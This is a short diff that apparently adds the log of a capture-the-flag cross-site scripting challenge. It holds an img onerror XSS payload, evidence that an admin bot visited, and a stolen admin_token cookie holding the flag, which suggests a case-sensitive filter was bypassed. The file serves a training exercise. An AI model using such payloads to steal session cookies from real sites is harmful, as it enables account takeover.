@@ -1,0 +1,5 @@
+results for: alert(1)</p></body></html>
+<img src=x onerror=alert(1)>
+{"bot":"visited"}
+{"c":"admin_token=FLAG{case_sensitive_filters_fail}"}
+[+] FLAG: FLAG{case_sensitive_filters_fail}
